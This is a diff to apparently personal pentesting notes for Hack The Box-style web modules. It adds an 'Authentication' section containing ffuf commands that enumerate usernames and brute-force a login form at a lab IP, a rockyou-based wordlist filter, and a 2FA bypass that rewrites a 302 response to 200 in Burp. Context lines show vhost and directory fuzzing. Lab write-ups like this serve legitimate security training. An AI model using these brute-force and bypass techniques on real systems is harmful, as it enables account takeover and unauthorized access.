@@ -3,7 +3,7 @@
 
 - Web proxies 
 - Info gathering 
-- [Fuzzing](#fuzzing)
+- [Fuzzing](#fuzzing) 
 - JavaScript 
 - XSS 
 - SQLi 
@@ -11,7 +11,7 @@
 - File uploads 
 - Server-side attacks 
 - Brute forcing 
-- Authentication 
+- [Authentication](#authentication) 
 - Web attacks 
 - File inclusion 
 - API attacks 
@@ -30,3 +30,18 @@ echo "{{IP}} hidden.fuzzing_fun.htb" | sudo tee -a /etc/hosts
 ffuf -u http://fuzzing_fun.htb:39091 -H "Host: FUZZ.fuzzing_fun.htb:39091" -w /usr/share/seclists/Discovery/Web-Content/common.txt -fc 403,404
 ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u http://hidden.fuzzing_fun.htb:39091/godeep/FUZZ -e .php,.html,.txt,.bak,.js -v -recursion
 ```
+
+---- 
+
+#### Authentication 
+
+```bash
+grep '[[:upper:]]' rockyou.txt | grep '[[:lower:]]' | grep '[[:digit:]]' | grep -E '.{12}' > sa.txt
+ffuf -w /opt/useful/seclists/Usernames/xato-net-10-million-usernames.txt -u http://154.57.164.77:37581/login.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username=FUZZ&password=invalid" -fr "Unknown username or password."
+ffuf -w ./sa.txt -u http://154.57.164.77:37581/login.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username=gladys&password=FUZZ" -fr "Invalid credentials."
+# OTP fuzzing is a red herring. 
+```
+At OTP page force open /profile.php then use Burp to change *302 Found* => **200 OK**. 
+
+---- 
+
